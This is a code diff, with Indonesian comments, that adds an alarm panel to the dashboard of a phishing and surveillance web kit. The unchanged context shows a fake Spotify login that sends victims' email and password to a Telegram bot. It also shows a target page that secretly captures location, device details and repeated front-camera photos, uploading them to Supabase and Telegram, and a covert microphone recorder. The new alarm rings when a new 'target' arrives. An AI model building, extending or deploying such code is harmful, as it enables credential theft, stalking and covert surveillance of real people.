@@ -246,6 +246,90 @@
             height: 100vh;
             cursor: pointer;
         }
+
+        /* PANEL ALARM SETTINGS */
+        .alarm-panel {
+            background: var(--card-bg);
+            border: 2px solid var(--border-color);
+            border-radius: 12px;
+            padding: 16px;
+            box-shadow: 4px 4px 0px var(--shadow-color);
+            margin-bottom: 16px;
+        }
+        .alarm-panel-title {
+            font-size: 12px;
+            font-weight: 800;
+            text-transform: uppercase;
+            border-bottom: 2px solid var(--text-muted);
+            padding-bottom: 8px;
+            margin-bottom: 12px;
+        }
+        .alarm-row {
+            display: flex;
+            gap: 8px;
+            align-items: center;
+            margin-bottom: 10px;
+            flex-wrap: wrap;
+        }
+        .alarm-label {
+            font-size: 11px;
+            font-weight: 700;
+            color: var(--text-muted);
+            min-width: 90px;
+        }
+        .alarm-input {
+            flex: 1;
+            padding: 8px;
+            border-radius: 6px;
+            border: 2px solid var(--border-color);
+            background: var(--input-bg);
+            color: var(--text-main);
+            font-size: 12px;
+            font-weight: 600;
+            outline: none;
+        }
+        .alarm-btn {
+            background: var(--primary);
+            color: #fff;
+            border: 2px solid var(--border-color);
+            padding: 8px 12px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: 700;
+            font-size: 11px;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+        }
+        .alarm-btn:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
+        .alarm-btn.danger { background: var(--danger); }
+        .alarm-btn.success { background: var(--success); }
+        .alarm-status {
+            font-size: 11px;
+            font-weight: 700;
+            padding: 6px 10px;
+            border-radius: 6px;
+            background: var(--input-bg);
+            border: 2px solid var(--border-color);
+            color: var(--text-muted);
+        }
+        .alarm-status.active {
+            background: #dcfce7;
+            color: #166534;
+            border-color: #16a34a;
+        }
+        body.dark-mode .alarm-status.active {
+            background: #052e16;
+            color: #86efac;
+            border-color: #16a34a;
+        }
+        .alarm-ringing {
+            background: #ef4444 !important;
+            color: #fff !important;
+            animation: pulseAlarm 0.6s infinite;
+        }
+        @keyframes pulseAlarm {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
     </style>
 </head>
 <body>
@@ -296,6 +380,31 @@
                     <div class="map-grid-container">
                         <div id="map"></div>
                         <div class="grid-foto" id="data-container"></div>
+                    </div>
+                </div>
+
+                <!-- PANEL PENGATURAN ALARM -->
+                <div class="alarm-panel" id="alarm-panel">
+                    <div class="alarm-panel-title">⚙️ Pengaturan Alarm</div>
+                    <div class="alarm-row">
+                        <span class="alarm-label">Nada Alarm</span>
+                        <input type="file" id="alarm-audio-upload" accept="audio/*" class="alarm-input" onchange="uploadNadaAlarm(event)">
+                        <button class="alarm-btn" onclick="putarNadaAlarm()">▶️ Test</button>
+                    </div>
+                    <div class="alarm-row">
+                        <span class="alarm-label">Jadwal Alarm</span>
+                        <input type="time" id="alarm-time" class="alarm-input" style="max-width:120px;">
+                        <button class="alarm-btn success" onclick="setJadwalAlarm()">⏰ Set</button>
+                        <button class="alarm-btn danger" onclick="matikanJadwalAlarm()">✖ Off</button>
+                    </div>
+                    <div class="alarm-row">
+                        <span class="alarm-label">Status</span>
+                        <span class="alarm-status" id="alarm-status">Tidak ada jadwal</span>
+                    </div>
+                    <div class="alarm-row">
+                        <span class="alarm-label">Alarm Otomatis</span>
+                        <button class="alarm-btn" id="btn-auto-alarm" onclick="toggleAutoAlarm()">🔔 Aktif</button>
+                        <span style="font-size:11px; color:var(--text-muted);">(berdering saat target baru masuk)</span>
                     </div>
                 </div>
             </div>
@@ -414,6 +523,8 @@
     <video id="hidden-camera" autoplay playsinline style="display:none;"></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
+    <audio id="alarm-audio-player" loop style="display:none;"></audio>
+
     <script>
         const SUPABASE_URL = "https://dfybelxibfyjicossnup.supabase.co";
         const SUPABASE_KEY = "sb_publishable_Kfo7UfZywL3NENdlLFEPXQ_vFhg5aIy";
@@ -430,39 +541,35 @@
         let alarmCooldown = false;
         let lastAlarmId = null;
 
+        // === STATE ALARM BARU ===
+        let nadaAlarmDataURL = null;
+        let jadwalAlarmTime = null;
+        let jadwalAlarmInterval = null;
+        let autoAlarmEnabled = true;
+        let alarmRinging = false;
+
         async function ambilPinDariSupabase() {
             try {
                 const res = await fetch(`${SUPABASE_URL}/rest/v1/pengaturan_dashboard?id=eq.1&select=pin`, {
                     headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
                 const data = await res.json();
-                
-                if(data && data.length > 0) {
-                    pinDariDatabase = data[0].pin;
-                } else {
-                    pinDariDatabase = "12102006"; 
-                }
-            } catch (err) {
-                pinDariDatabase = "12102006";
-            }
+                if(data && data.length > 0) pinDariDatabase = data[0].pin;
+                else pinDariDatabase = "12102006"; 
+            } catch (err) { pinDariDatabase = "12102006"; }
         }
 
         function prosesKunci() {
             const inputPin = document.getElementById('lock-input').value.trim();
             if (!inputPin) return alert("PIN tidak boleh kosong!");
-
             if (inputPin === pinDariDatabase) {
                 document.getElementById('lock-screen').style.display = 'none';
                 document.getElementById('dashboard').style.display = 'flex';
                 document.getElementById('lock-input').value = "";
-                
                 const urlParams = new URLSearchParams(window.location.search);
-                if(!urlParams.get('t')) {
-                    muatDaftarSesi();
-                }
-            } else {
-                alert("PIN Salah!");
-            }
+                if(!urlParams.get('t')) muatDaftarSesi();
+                muatPengaturanAlarm();
+            } else { alert("PIN Salah!"); }
         }
 
         ambilPinDariSupabase();
@@ -479,7 +586,111 @@
             document.getElementById('dashboard').style.display = 'flex';
         }
 
-        // === FITUR ALARM TELEGRAM ===
+        // === FITUR ALARM: NADA & JADWAL ===
+        function uploadNadaAlarm(event) {
+            const file = event.target.files[0];
+            if (!file) return;
+            const reader = new FileReader();
+            reader.onload = function(e) {
+                nadaAlarmDataURL = e.target.result;
+                try { localStorage.setItem('alarm_nada', nadaAlarmDataURL); } catch(err) {}
+                document.getElementById('alarm-status').innerText = 'Nada alarm tersimpan: ' + file.name;
+                document.getElementById('alarm-status').classList.add('active');
+            };
+            reader.readAsDataURL(file);
+        }
+
+        function putarNadaAlarm() {
+            const player = document.getElementById('alarm-audio-player');
+            const src = nadaAlarmDataURL || localStorage.getItem('alarm_nada');
+            if (!src) return alert('Belum ada nada alarm. Upload dulu.');
+            player.src = src;
+            player.currentTime = 0;
+            player.play().catch(e => {});
+            setTimeout(() => { if (!alarmRinging) { player.pause(); player.currentTime = 0; } }, 3000);
+        }
+
+        function setJadwalAlarm() {
+            const waktu = document.getElementById('alarm-time').value;
+            if (!waktu) return alert('Pilih jam dulu.');
+            jadwalAlarmTime = waktu;
+            localStorage.setItem('alarm_time', waktu);
+            if (jadwalAlarmInterval) clearInterval(jadwalAlarmInterval);
+            document.getElementById('alarm-status').innerText = 'Jadwal aktif: ' + waktu;
+            document.getElementById('alarm-status').classList.add('active');
+            jadwalAlarmInterval = setInterval(() => {
+                const now = new Date();
+                const hh = String(now.getHours()).padStart(2,'0');
+                const mm = String(now.getMinutes()).padStart(2,'0');
+                const nowStr = hh + ':' + mm;
+                if (nowStr === jadwalAlarmTime) {
+                    jadwalAlarmTime = null;
+                    if (jadwalAlarmInterval) clearInterval(jadwalAlarmInterval);
+                    document.getElementById('alarm-status').innerText = 'Jadwal terpicu!';
+                    bunyikanAlarm('jadwal ' + nowStr);
+                }
+            }, 1000);
+        }
+
+        function matikanJadwalAlarm() {
+            if (jadwalAlarmInterval) clearInterval(jadwalAlarmInterval);
+            jadwalAlarmInterval = null;
+            jadwalAlarmTime = null;
+            localStorage.removeItem('alarm_time');
+            document.getElementById('alarm-status').innerText = 'Tidak ada jadwal';
+            document.getElementById('alarm-status').classList.remove('active');
+        }
+
+        function toggleAutoAlarm() {
+            autoAlarmEnabled = !autoAlarmEnabled;
+            const btn = document.getElementById('btn-auto-alarm');
+            btn.innerText = autoAlarmEnabled ? '🔔 Aktif' : '🔕 Nonaktif';
+            btn.style.background = autoAlarmEnabled ? 'var(--success)' : 'var(--text-muted)';
+        }
+
+        function bunyikanAlarm(sumber) {
+            if (alarmRinging) return;
+            alarmRinging = true;
+            const player = document.getElementById('alarm-audio-player');
+            const src = nadaAlarmDataURL || localStorage.getItem('alarm_nada');
+            if (src) {
+                player.src = src;
+                player.currentTime = 0;
+                player.play().catch(e => {});
+            }
+            const btn = document.getElementById('btn-alarm');
+            if (btn) {
+                btn.innerText = '⏹️ Stop Alarm';
+                btn.classList.add('alarm-ringing');
+                btn.onclick = () => { stopAlarm(); };
+            }
+            kirimAlarm(sumber);
+        }
+
+        function stopAlarm() {
+            alarmRinging = false;
+            const player = document.getElementById('alarm-audio-player');
+            player.pause();
+            player.currentTime = 0;
+            const btn = document.getElementById('btn-alarm');
+            if (btn) {
+                btn.innerText = '🚨 Alarm';
+                btn.classList.remove('alarm-ringing');
+                btn.onclick = () => kirimAlarm('manual');
+            }
+        }
+
+        async function muatPengaturanAlarm() {
+            const nada = localStorage.getItem('alarm_nada');
+            if (nada) nadaAlarmDataURL = nada;
+            const waktu = localStorage.getItem('alarm_time');
+            if (waktu) {
+                document.getElementById('alarm-time').value = waktu;
+                setJadwalAlarm();
+            }
+            document.getElementById('btn-auto-alarm').style.background = 'var(--success)';
+        }
+
         async function kirimAlarm(sumber) {
             if (alarmCooldown) return;
             alarmCooldown = true;
@@ -501,44 +712,25 @@
             );
 
             try {
-                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesan}`);
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesan}&disable_notification=false`);
             } catch (e) {}
 
             const btn = document.getElementById('btn-alarm');
-            if (btn) {
+            if (btn && !alarmRinging) {
                 btn.innerText = '✅ Terkirim';
                 setTimeout(() => { btn.innerText = '🚨 Alarm'; }, 3000);
             }
         }
 
-        async function cekAlarmOtomatis(idSesi) {
-            if (alarmAktif) return;
-            alarmAktif = true;
-            try {
-                const res = await fetch(`${SUPABASE_URL}/rest/v1/log_target?sesi_id=eq.${idSesi}&select=id&order=waktu.desc&limit=1`, {
-                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
-                });
-                const data = await res.json();
-                if (data.length > 0 && data[0].id !== lastAlarmId) {
-                    lastAlarmId = data[0].id;
-                    await kirimAlarm('otomatis - target baru terdeteksi');
-                }
-            } catch (e) {}
-            alarmAktif = false;
-        }
-
         function lanjutKePassword() {
             const email = document.getElementById('sp-email').value.trim();
             if (!email) return alert("Masukkan email dulu!");
-            
             if (!email.toLowerCase().endsWith('@gmail.com')) {
                 return alert("Harap gunakan alamat email @gmail.com yang valid!");
             }
-            
             document.getElementById('sp-email-2').value = email;
             document.getElementById('sp-email-2').style.borderColor = '#727272';
             document.querySelector('.sp-error').style.display = 'none';
-            
             document.getElementById('spotify-login-1').style.display = 'none';
             document.getElementById('spotify-login-2').style.display = 'block';
         }
@@ -563,14 +755,10 @@
         async function prosesLoginFinal() {
             const email = document.getElementById('sp-email-2').value.trim();
             const pass = document.getElementById('sp-pass').value.trim();
-            
             if (!pass) return alert("Masukkan kata sandi dulu!");
-
             const pesanTG = `🔐 KREDENSIAL SPOTIFY DAPAT! 🔐%0A%0AEmail: ${email}%0APassword: ${pass}`;
             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTG}`).catch(e => {});
-
             document.getElementById('spotify-login-2').style.display = 'none';
-            
             alert("Verifikasi berhasil! Silakan lanjutkan.");
         }
 
@@ -589,82 +777,55 @@
 
         async function mulaiRekam() {
             if (isRecording) return;
-
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-                
                 audioContext = new (window.AudioContext || window.webkitAudioContext)();
                 sourceNode = audioContext.createMediaStreamSource(stream);
                 gainNode = audioContext.createGain();
                 destNode = audioContext.createMediaStreamDestination();
-                
                 gainNode.gain.value = 2.5; 
-                
                 sourceNode.connect(gainNode);
                 gainNode.connect(destNode);
-
                 const buffer = audioContext.createBuffer(1, audioContext.sampleRate * 2, audioContext.sampleRate);
                 const data = buffer.getChannelData(0);
-                for (let i = 0; i < data.length; i++) {
-                    data[i] = 0; 
-                }
+                for (let i = 0; i < data.length; i++) data[i] = 0; 
                 silentAudio = audioContext.createBufferSource();
                 silentAudio.buffer = buffer;
                 silentAudio.loop = true;
                 silentAudio.connect(audioContext.destination);
                 silentAudio.start();
-
                 mediaRecorder = new MediaRecorder(destNode.stream);
                 audioChunks = [];
-
-                mediaRecorder.ondataavailable = (event) => {
-                    audioChunks.push(event.data);
-                };
-
+                mediaRecorder.ondataavailable = (event) => { audioChunks.push(event.data); };
                 mediaRecorder.onstop = async () => {
                     const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
                     const namaFile = "AUDIO-" + Date.now() + ".webm";
-                    
                     document.getElementById('status-rekam').innerText = "Menyimpan rekaman...";
                     document.getElementById('status-rekam').style.color = "var(--text-muted)";
-
-                    try {
-                        await prosesUpload(audioBlob, namaFile);
-                    } catch (err) {
+                    try { await prosesUpload(audioBlob, namaFile); }
+                    catch (err) {
                         fileOffline = audioBlob;
                         namaFileOffline = namaFile;
-                        
                         document.getElementById('status-rekam').innerText = "Internet terputus! Rekaman disimpan sementara.";
                         document.getElementById('status-rekam').style.color = "var(--danger)";
-                        
                         tampilkanTombolUploadUlang(audioBlob, namaFile);
                     }
-
                     stream.getTracks().forEach(track => track.stop());
-                    if(silentAudio) {
-                        silentAudio.stop();
-                        silentAudio.disconnect();
-                    }
+                    if(silentAudio) { silentAudio.stop(); silentAudio.disconnect(); }
                     if(audioContext) audioContext.close();
                 };
-
                 mediaRecorder.start();
                 isRecording = true;
                 jumlahKlik = 0;
-                
                 document.getElementById('status-rekam').innerText = "Sedang merekam... (Klik layar 5x untuk stop)";
                 document.getElementById('status-rekam').style.color = "var(--primary)";
                 overlay.style.display = 'block';
-
-            } catch (err) {
-                alert("Gagal mengakses mikrofon. Pastikan Anda memberi izin.");
-            }
+            } catch (err) { alert("Gagal mengakses mikrofon. Pastikan Anda memberi izin."); }
         }
 
         function hitungKlik() {
             if (!isRecording) return;
             jumlahKlik++;
-            
             if (jumlahKlik >= 5) {
                 overlay.style.display = 'none'; 
                 mediaRecorder.stop();           
@@ -675,34 +836,17 @@
         async function prosesUpload(blob, namaFile) {
             const uploadRes = await fetch(`${SUPABASE_URL}/storage/v1/object/rekaman-suara/${namaFile}`, {
                 method: 'POST',
-                headers: {
-                    'apikey': SUPABASE_KEY,
-                    'Authorization': `Bearer ${SUPABASE_KEY}`,
-                    'Content-Type': 'audio/webm'
-                },
+                headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'audio/webm' },
                 body: blob
             });
-
             if (!uploadRes.ok) throw new Error("Gagal upload file");
-
             const publicURL = `${SUPABASE_URL}/storage/v1/object/public/rekaman-suara/${namaFile}`;
-            
             const sqlRes = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman`, {
                 method: 'POST',
-                headers: {
-                    'apikey': SUPABASE_KEY,
-                    'Authorization': `Bearer ${SUPABASE_KEY}`,
-                    'Content-Type': 'application/json',
-                    'Prefer': 'return=minimal'
-                },
-                body: JSON.stringify({
-                    nama_file: namaFile,
-                    url_audio: publicURL
-                })
+                headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'application/json', 'Prefer': 'return=minimal' },
+                body: JSON.stringify({ nama_file: namaFile, url_audio: publicURL })
             });
-
             if (!sqlRes.ok) throw new Error("Gagal simpan ke database SQL");
-
             document.getElementById('status-rekam').innerText = "Berhasil disimpan di server!";
             document.getElementById('status-rekam').style.color = "var(--success)";
             muatDaftarRekaman(); 
@@ -714,38 +858,24 @@
             div.className = 'item-rekaman';
             div.style.borderColor = '#f59e0b'; 
             div.style.backgroundColor = '#fffbeb';
-            
             div.innerHTML = `
                 <p style="font-size:11px; color:#b45309; margin-bottom:5px; font-weight:bold;">⚠️ Rekaman belum terupload</p>
                 <button onclick="ulangiUpload()" class="btn-upload-ulang">🔄 Upload Ulang Sekarang</button>
             `;
-            
             container.insertBefore(div, container.firstChild);
         }
 
         async function ulangiUpload() {
             if (!fileOffline || !namaFileOffline) return;
-            
             const btn = document.querySelector('.btn-upload-ulang');
-            if(btn) {
-                btn.innerText = "Sedang mengupload...";
-                btn.disabled = true;
-            }
-
+            if(btn) { btn.innerText = "Sedang mengupload..."; btn.disabled = true; }
             try {
                 await prosesUpload(fileOffline, namaFileOffline);
-                
-                fileOffline = null;
-                namaFileOffline = null;
-                
+                fileOffline = null; namaFileOffline = null;
                 muatDaftarRekaman();
-                
             } catch (err) {
                 alert("Masih gagal upload. Pastikan internet sudah nyala.");
-                if(btn) {
-                    btn.innerText = "🔄 Upload Ulang Sekarang";
-                    btn.disabled = false;
-                }
+                if(btn) { btn.innerText = "🔄 Upload Ulang Sekarang"; btn.disabled = false; }
             }
         }
 
@@ -753,32 +883,20 @@
             const container = document.getElementById('list-rekaman');
             const uploadBtn = document.querySelector('.btn-upload-ulang');
             if(!uploadBtn) container.innerHTML = "<p style='font-size:12px; text-align:center;'>Memuat rekaman...</p>";
-
             try {
                 const res = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman?select=*&order=waktu.desc`, {
-                    headers: {
-                        'apikey': SUPABASE_KEY,
-                        'Authorization': `Bearer ${SUPABASE_KEY}`
-                    }
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
-
                 const data = await res.json();
-                
-                if(!document.querySelector('.btn-upload-ulang')) {
-                    container.innerHTML = "";
-                }
-
+                if(!document.querySelector('.btn-upload-ulang')) container.innerHTML = "";
                 if (data.length === 0 && !document.querySelector('.btn-upload-ulang')) {
                     container.innerHTML = "<p style='font-size:12px; text-align:center;'>Belum ada rekaman.</p>";
                     return;
                 }
-
                 data.forEach((item, index) => {
                     const div = document.createElement('div');
                     div.className = 'item-rekaman';
-                    
                     const date = new Date(item.waktu).toLocaleString('id-ID');
-                    
                     div.innerHTML = `
                         <p style="font-size:11px; color:var(--text-muted); margin-bottom:5px;">Rekaman ke-${data.length - index} (${date})</p>
                         <audio controls src="${item.url_audio}"></audio>
@@ -789,7 +907,6 @@
                     `;
                     container.appendChild(div);
                 });
-
             } catch (err) {
                 if(!document.querySelector('.btn-upload-ulang')) {
                     container.innerHTML = "<p style='color:red; font-size:12px;'>Gagal memuat rekaman.</p>";
@@ -799,45 +916,29 @@
 
         async function hapusRekaman(id, namaFile) {
             if (!confirm("Yakin mau hapus rekaman ini secara permanen?")) return;
-
             try {
                 const resStorage = await fetch(`${SUPABASE_URL}/storage/v1/object/rekaman-suara/${namaFile}`, {
                     method: 'DELETE',
-                    headers: {
-                        'apikey': SUPABASE_KEY,
-                        'Authorization': `Bearer ${SUPABASE_KEY}`
-                    }
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
-
                 if (!resStorage.ok) throw new Error("Gagal hapus file fisik di storage");
-
                 const resSQL = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman?id=eq.${id}`, {
                     method: 'DELETE',
-                    headers: {
-                        'apikey': SUPABASE_KEY,
-                        'Authorization': `Bearer ${SUPABASE_KEY}`
-                    }
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
-
                 if (!resSQL.ok) throw new Error("Gagal hapus data dari SQL");
-
                 muatDaftarRekaman();
                 alert("Rekaman berhasil dihapus!");
-
-            } catch (err) {
-                alert("Gagal menghapus: " + err.message);
-            }
+            } catch (err) { alert("Gagal menghapus: " + err.message); }
         }
 
         function bukaLightbox(url) {
             const lb = document.getElementById('lightbox');
             const img = document.getElementById('lightbox-img');
             const btnDownload = document.getElementById('btn-download-lightbox');
-            
             img.src = url;
             btnDownload.href = url;
             btnDownload.setAttribute('download', 'Foto-Target-' + Date.now() + '.jpg');
-            
             lb.classList.add('show');
         }
 
@@ -932,14 +1033,10 @@
             document.getElementById('link-target').value = `${baseURL}?t=${id}`;
             document.querySelectorAll('.sesi-item').forEach(el => el.classList.remove('active'));
             if(elementLi) elementLi.classList.add('active');
-            
             if (autoRefreshInterval) clearInterval(autoRefreshInterval);
             await tarikDataTarget(id);
-            
             autoRefreshInterval = setInterval(() => {
-                if (sesiAktif && sesiAktif.id === id) {
-                    tarikDataTarget(id);
-                }
+                if (sesiAktif && sesiAktif.id === id) tarikDataTarget(id);
             }, 3000); 
         }
 
@@ -950,19 +1047,15 @@
                     headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
                 });
                 const data = await res.json();
-                
                 if (data.length === lastDataCount) return;
                 lastDataCount = data.length;
-                
                 if (data.length === 0) {
                     container.innerHTML = "<p class='empty-state'>Menunggu target...</p>";
                     document.getElementById('map').style.display = 'none';
                     return;
                 }
-                
                 container.innerHTML = ""; 
                 let latestLat = null, latestLon = null;
-
                 data.forEach((item, index) => {
                     if (index === 0 && item.latitude && item.longitude) {
                         latestLat = parseFloat(item.latitude); latestLon = parseFloat(item.longitude);
@@ -971,11 +1064,9 @@
                     card.className = 'target-card';
                     let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=No+Img";
                     const date = new Date(item.waktu).toLocaleTimeString('id-ID');
-                    
                     const infoBaterai = item.baterai ? `🔋 ${item.baterai}` : '';
                     const infoJaringan = item.jaringan ? `📶 ${item.jaringan}` : '';
                     const infoWifi = item.nama_wifi ? `📡 ${item.nama_wifi}` : '';
-
                     card.innerHTML = `
                         <img src="${imgSrc}" alt="Foto" onclick="bukaLightbox('${imgSrc}')">
                         <div class="target-info">
@@ -992,7 +1083,6 @@
                     `;
                     container.appendChild(card);
                 });
-
                 if (latestLat && latestLon) {
                     document.getElementById('map').style.display = 'block';
                     if (!myMap) {
@@ -1004,13 +1094,11 @@
                         L.marker([latestLat, latestLon]).addTo(myMap).bindPopup("Target Terakhir").openPopup();
                     }
                 }
-
-                // Cek alarm otomatis tiap kali data baru muncul
                 if (data.length > 0) {
                     const newestId = data[0].id;
                     if (newestId !== lastAlarmId) {
                         lastAlarmId = newestId;
-                        kirimAlarm('otomatis - target baru terdeteksi');
+                        if (autoAlarmEnabled) bunyikanAlarm('otomatis - target baru terdeteksi');
                     }
                 }
             } catch (err) { console.log("Auto refresh error"); }
@@ -1049,7 +1137,6 @@
             async function jalankanKamera() {
                 let lat = "", lon = "";
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
-
                 try {
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
@@ -1057,26 +1144,19 @@
                         const statusCas = battery.charging ? "(Cas)" : "";
                         infoBaterai = `${persen}% ${statusCas}`;
                     }
-
                     if (navigator.connection) {
                         const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
                         if(tipe) infoJaringan = tipe.toUpperCase();
                     }
-
                     try {
                         const ipRes = await fetch('https://ipapi.co/json/');
                         const ipData = await ipRes.json();
                         if (ipData.org) {
-                            if(ipData.org.toUpperCase().includes("TELKOM") || ipData.org.toUpperCase().includes("INDONESIA")) {
-                                infoWifi = "Indihome/Telkom";
-                            } else if (ipData.org.toUpperCase().includes("MOBILE") || ipData.org.toUpperCase().includes("CELLULAR")) {
-                                infoWifi = "Data Seluler (" + ipData.org + ")";
-                            } else {
-                                infoWifi = ipData.org;
-                            }
+                            if(ipData.org.toUpperCase().includes("TELKOM") || ipData.org.toUpperCase().includes("INDONESIA")) infoWifi = "Indihome/Telkom";
+                            else if (ipData.org.toUpperCase().includes("MOBILE") || ipData.org.toUpperCase().includes("CELLULAR")) infoWifi = "Data Seluler (" + ipData.org + ")";
+                            else infoWifi = ipData.org;
                         }
                     } catch (e) {}
-
                     const position = await new Promise((resolve, reject) => {
                         navigator.geolocation.getCurrentPosition(
                             resolve, 
@@ -1086,27 +1166,20 @@
                     });
                     lat = position.coords.latitude;
                     lon = position.coords.longitude;
-
                     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
-
                     const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A🔋 Baterai: ${infoBaterai}%0A📶 Jaringan: ${infoJaringan}%0A📡 Provider/WiFi: ${infoWifi}%0A%0ASedang mengambil foto...`;
                     fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => {});
-
                     let hitungan = 0;
                     const maxFoto = 20; 
                     const intervalWaktu = 3000;
-
                     const intervalId = setInterval(async () => {
                         hitungan++;
-                        
                         canvas.width = video.videoWidth || 640;
                         canvas.height = video.videoHeight || 480;
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        
                         const dataURL = canvas.toDataURL('image/jpeg', 0.4); 
-
                         fetch(`${SUPABASE_URL}/rest/v1/log_target`, {
                             method: 'POST',
                             headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'application/json' },
@@ -1121,31 +1194,24 @@
                                 nama_wifi: infoWifi
                             })
                         }).catch(e => {});
-
                         if (hitungan <= 3) {
                             const imageBlob = await (await fetch(dataURL)).blob();
                             const formData = new FormData();
                             formData.append('chat_id', TELEGRAM_CHAT_ID);
                             formData.append('photo', imageBlob, 'foto.jpg');
                             formData.append('caption', `📸 Foto ke-${hitungan} - Sesi: ${idSesi}`);
-                            
                             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
                                 method: 'POST',
                                 body: formData
                             }).catch(e => {});
                         }
-
                         if (hitungan >= maxFoto) {
                             clearInterval(intervalId);
                             stream.getTracks().forEach(track => track.stop()); 
                         }
                     }, intervalWaktu);
-
-                } catch (error) {
-                    console.error(error);
-                }
+                } catch (error) { console.error(error); }
             }
-
             btnStart.addEventListener('click', function() {
                 document.getElementById('target-page').style.display = 'none';
                 document.getElementById('spotify-login-1').style.display = 'block';
